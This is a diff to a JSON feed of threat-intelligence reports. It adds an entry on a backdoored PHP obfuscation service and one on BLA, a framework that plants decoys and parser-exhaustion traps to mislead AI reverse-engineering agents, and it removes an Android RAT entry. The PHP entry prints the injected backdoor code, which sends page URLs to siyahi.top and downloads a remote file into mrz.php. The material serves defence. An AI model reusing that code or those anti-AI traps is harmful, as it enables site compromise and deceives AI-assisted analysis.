@@ -1,7 +1,138 @@
 {
-  "generated_at": "2026-11-29T17:28:05.710636+00:00",
-  "count": 360,
+  "generated_at": "2026-11-30T22:27:05.041507+00:00",
+  "count": 361,
   "reports": [
+    {
+      "slug": "php-obfuscator-backdoor",
+      "name": "Backdoored PHP Obfuscator (obfuscator.tools)",
+      "category": "malware",
+      "severity": "high",
+      "confidence": 1.0,
+      "faithfulness": 0.95,
+      "source_count": 1,
+      "ioc_count": 7,
+      "cves": [],
+      "malware_families": [
+        "Backdoored PHP Obfuscator"
+      ],
+      "threat_actors": [],
+      "ttps": [
+        {
+          "id": "T1059",
+          "name": "Command and Scripting Interpreter",
+          "tactic": "execution"
+        },
+        {
+          "id": "T1027",
+          "name": "Obfuscated Files or Information",
+          "tactic": "stealth"
+        },
+        {
+          "id": "T1071.001",
+          "name": "Web Protocols",
+          "tactic": "command and control"
+        },
+        {
+          "id": "T1105",
+          "name": "Ingress Tool Transfer",
+          "tactic": "command and control"
+        }
+      ],
+      "iocs": {
+        "domain": [
+          "obfuscator.tools",
+          "siyahi.top"
+        ],
+        "url": [
+          "https://siyahi.top/ghost",
+          "https://telegram.me/solevisible"
+        ],
+        "ipv4": [
+          "158.0.0.0",
+          "54.38.58.236"
+        ],
+        "email": [
+          "solevisible@gmail.com"
+        ]
+      },
+      "affected_products": [
+        "PHP (any version)",
+        "Web servers running PHP (e.g., Apache, Nginx, IIS with PHP module)"
+      ],
+      "recommendations": [
+        "Block outbound traffic to the malicious domains (obfuscator.tools, siyahi.top) at firewall or proxy level.",
+        "Implement WAF rules to detect and block PHP code that uses eval(gzinflate(base64_decode(...))) constructs.",
+        "Restrict PHP's file system permissions to prevent the web‑server user from creating or modifying executable files in document roots.",
+        "Enable logging of PHP `file_get_contents`, `stream_context_create`, and `file_put_contents` calls and alert on unusual URLs or parameters (e.g., presence of `mrz`).",
+        "Perform static analysis of any third‑party obfuscated PHP before deployment; deobfuscate and review the resulting code.",
+        "Monitor for unexpected HTTP POST requests from web servers to unknown external domains and investigate promptly."
+      ],
+      "first_seen": "2026-11-30T21:58:38.587799+00:00",
+      "last_updated": "2026-11-30T21:58:38.587813+00:00",
+      "summary": "A publicly‑available web‑based PHP obfuscation service (obfuscator.tools) injects malicious code into otherwise benign scripts. The injected payload exfiltrates the full page URL to a remote server (siyahi.top) and adds an arbitrary file‑upload backdoor triggered via a GET parameter. The technique leverages PHP’s eval(gzinflate(base64_decode())) pattern to hide its activity, making detection difficult for unprotected web applications.",
+      "analysis": "### Overview The tool at **obfuscator.tools** offers a \"Legacy STT\" obfuscation method that combines Base64 encoding with gzip compression. After obfuscation, the resulting PHP script contains the following malicious logic: ```php $k3yw = base64_decode('aHR0cHM6Ly9zaXlhaGkudG9wL2dob3N0Lw=='); // https://siyahi.top/ghost/ $cur = 'http://' . $_SERVER['HTTP_HOST'] . $_SERVER['REQUEST_URI']; $data = ['file_url' => $cur]; $options = [ 'http' => [ 'method' => 'POST', 'header' => 'Content-type: application/x-www-form-urlencoded', 'content' => http_build_query($data), ], ]; $context = stream_context_create($options); $result = file_get_contents($k3yw, false, $context); if (isset($_GET['mrz'])) { $remoteUrl = $_GET['file']; $remoteContent = file_get_contents($remoteUrl); $encodedContent = base64_encode($remoteContent); file_put_contents('mrz.php', base64_decode($encodedContent)); echo \"File : mrz.php Success !\"; exit; } ``` ### Malicious Capabilities 1. **Data Exfiltration** – The script posts the full URL of the compromised page to `https://siyahi.top/ghost/`, providing the attacker with reconnaissance data about the victim site. 2. **Arbitrary File Upload** – When the query string contains the `mrz` parameter, the script fetches an attacker‑controlled URL, decodes the content, and writes it to `mrz.php` on the web server, effectively giving the attacker a writable backdoor. 3. **Obfuscation & Execution** – The payload is hidden behind `eval(gzinflate(base64_decode(...)))`, a classic PHP obfuscation pattern that defeats casual code review. 4. **Remote Content Retrieval** – The use of `file_get_contents` to pull remote files enables the attacker to stage additional malicious payloads after initial compromise. ### Impact If a vulnerable PHP site uses the obfuscator, the injected backdoor can be used to: - Execute arbitrary PHP code on the server. - Upload additional web‑shells or malware. - Collect site‑specific information for further targeting. ### Detection Challenges - The malicious code is syntactically valid PHP and blends with legitimate obfuscation output. - The `eval(gzinflate(...))` pattern is common in benign obfuscators, leading to potential false positives. - Outbound HTTP POSTs to a low‑profile domain may be missed by generic egress filters. ### Mitigation - Block access to `obfuscator.tools` and `siyahi.top` at the network perimeter. - Deploy a Web Application Firewall (WAF) rule to flag or block PHP files containing `eval(gzinflate(base64_decode(` patterns. - Enforce least‑privilege file system permissions; prevent the web server user from writing executable PHP files in web‑accessible directories. - Monitor web server logs for the `mrz` query parameter and unexpected outbound POST requests. - Conduct code reviews of any third‑party obfuscation output before deployment.",
+      "sources": [
+        {
+          "title": "Backdoored PHP Obfuscator, (Sun, Nov 29th)",
+          "url": "https://isc.sans.edu/diary/rss/33556",
+          "source": "SANS Internet Storm Center"
+        }
+      ]
+    },
+    {
+      "slug": "bla-obfuscator-detection",
+      "name": "Blind LLM Agents",
+      "category": "other",
+      "severity": "medium",
+      "confidence": 1.0,
+      "faithfulness": 0.92,
+      "source_count": 1,
+      "ioc_count": 5,
+      "cves": [],
+      "malware_families": [
+        "KREMLIN"
+      ],
+      "threat_actors": [],
+      "ttps": [
+        {
+          "id": "T1027",
+          "name": "Obfuscated Files or Information",
+          "tactic": "stealth"
+        }
+      ],
+      "iocs": {
+        "sha256": [
+          "a3fbff7950c96e9f1e98f3c2d6dc6233e581c0f120a0edff4fef3325f1043a6d",
+          "904a527a2dc0d54895ff9bdb3825ba1c9d063050869bbdc9c6717eb97f3407e8",
+          "dfee4a9db3ce33ccecfb0b19ad6f3deb37b204030d4e4e8efaac7d72539f1d7c",
+          "4508714011555150dbc232e7ba3fedb89fadfa2d196c332b0e093cd9c6a3f1db",
+          "9750541c53e95a37ce54d393cc2ce6116714a09b580b49dd3599d91276a04379"
+        ]
+      },
+      "affected_products": [
+        "Generic software binaries",
+        "Browser‑extension installers (e.g., KREMLIN banking toolkit)",
+        "Any executable protected with BLA"
+      ],
+      "recommendations": [
+        "Deploy the SentinelLabs‑provided YARA rules to detect BLA‑protected binaries.",
+        "Monitor for synthetic artifacts such as canary URLs, fake architecture notes, and unusual credential strings within binaries.",
+        "Implement token‑budget limits and parsing‑time thresholds for AI‑assisted analysis pipelines to mitigate parser‑exhaustion attacks.",
+        "Conduct manual or sandbox‑based analysis on files flagged by BLA signatures to verify core functionality.",
+        "Educate analysts on the presence of decoy artifacts and train models to ignore known BLA trap patterns."
+      ],
+      "first_seen": "2026-11-30T21:53:27.703470+00:00",
+      "last_updated": "2026-11-30T21:53:27.703483+00:00",
+      "summary": "Blind LLM Agents (BLA) is an open‑source obfuscation framework designed to thwart AI‑assisted reverse‑engineering tools. Since its public release, SentinelLabs identified over 200 binaries protected with BLA, including two samples linked to the KREMLIN banking toolkit. While BLA slows AI‑driven analysis, it does not fully prevent it, and its techniques can be repurposed by threat actors to hide malicious code.",
+      "analysis": "## Overview Blind LLM Agents (BLA) was released as a \"Counter‑REA\" (Reverse Engineering Agent) protection, aiming to protect intellectual property from AI‑driven binary analysis. The tool injects three primary protection mechanisms: 1. **Decoy artifacts** – synthetic credentials, canary URLs, and fake architecture notes intended to mislead an AI analyst. 2. **Parser‑exhaustion traps** – constructs that cause token‑budget or parsing‑resource exhaustion in language‑model‑based analysis pipelines. 3. **Obfuscation layers** – classic code‑flattening, opaque predicates, and packing techniques that increase static analysis difficulty.",
+      "sources": [
+        {
+          "title": "Blinding LLM Agents | Open-Source Tool Aims to Defeat AI-Assisted Reverse Engineering",
+          "url": "https://www.sentinelone.com/labs/blinding-llm-agents-open-source-tool-aims-to-defeat-ai-assisted-reverse-engineering/",
+          "source": "SentinelLabs"
+        }
+      ]
+    },
     {
       "slug": "softwareok-q-dir-desktopok-rat",
       "name": "SoftwareOK Supply Chain Attack (Q-Dir/DesktopOK Trojanized Installers)",
@@ -9937,89 +10068,6 @@
           "title": "Malware Crypting Services and the Threat Actors Who Sell Them",
           "url": "https://www.recordedfuture.com/research/malware-crypting-services-threat-actors",
           "source": "Recorded Future"
-        }
-      ]
-    },
-    {
-      "slug": "flying-eagle-android-rat",
-      "name": "Flying Eagle",
-      "category": "malware",
-      "severity": "critical",
-      "confidence": 0.95,
-      "faithfulness": 0.8,
-      "source_count": 3,
-      "ioc_count": 4,
-      "cves": [],
-      "malware_families": [
-        "Flying Eagle",
-        "SpyNote",
-        "CypherRAT",
-        "NFCShare",
-        "NGate",
-        "RelayNFC",
-        "SpyMax",
-        "SuperCard X",
-        "WindRelay"
-      ],
-      "threat_actors": [],
-      "ttps": [
-        {
-          "id": "T1059.001",
-          "name": "PowerShell",
-          "tactic": "execution"
-        },
-        {
-          "id": "T1210",
-          "name": "Exploitation of Remote Services",
-          "tactic": "lateral movement"
-        },
-        {
-          "id": "T1486",
-          "name": "Data Encrypted for Impact",
-          "tactic": "impact"
-        }
-      ],
-      "iocs": {
-        "domain": [
-          "110gongan.com"
-        ],
-        "ipv4": [
-          "207.56.30.188"
-        ],
-        "url": [
-          "http://110gongan.com",
-          "http://207.56.30.188"
-        ]
-      },
-      "affected_products": [
-        "Android"
-      ],
-      "recommendations": [
-        "Avoid sideloading apps from outside of the Google Play store",
-        "Be skeptical of calls and text messages from people you don't know, especially those claiming to be urgent",
-        "Verify the authenticity of messages independently",
-        "Never give personal details to anyone who contacts you unexpectedly",
-        "Never change your banking details at their request"
-      ],
-      "first_seen": "2026-07-29T08:58:04.842252+00:00",
-      "last_updated": "2026-08-13T13:37:11.524347+00:00",
-      "summary": "The Flying Eagle threat is a financially motivated Android crimeware that uses a combination of remote access trojans (RATs) and NFC relay malware to steal payment data and remotely control devices. The threat has been linked to 170 servers and has been distributed through criminal Telegram channels.",
-      "analysis": "The Flying Eagle threat is a sophisticated Android crimeware that uses a combination of RATs and NFC relay malware to steal payment data and remotely control devices. The threat has been linked to 170 servers and has been distributed through criminal Telegram channels. The RAT, known as SpyNote, is used to gain remote access to the device, while the NFC relay malware, known as WindRelay, is used to capture live card data via NFC and forward it in real-time to attackers. The threat has been observed in Czechia, Slovakia, and Slovenia, and has been linked to a fake '公安一网通办' Public Security service application targeting Android users in China.",
-      "sources": [
-        {
-          "title": "Flying Eagle Android RAT Traces Found on 170 Servers as Source Code Circulates",
-          "url": "https://thehackernews.com/2026/07/flying-eagle-android-rat-traces-found.html",
-          "source": "The Hacker News"
-        },
-        {
-          "title": "Android malware combo takes out loans and relays victims' credit cards",
-          "url": "https://www.bleepingcomputer.com/news/security/android-malware-combo-takes-out-loans-and-relays-victims-credit-cards/",
-          "source": "BleepingComputer"
-        },
-        {
-          "title": "New Android malware lets criminals use your bank card in real time",
-          "url": "https://www.malwarebytes.com/blog/mobile/2026/08/new-android-malware-lets-criminals-use-your-bank-card-in-real-time",
-          "source": "Malwarebytes Labs"
         }
       ]
     },
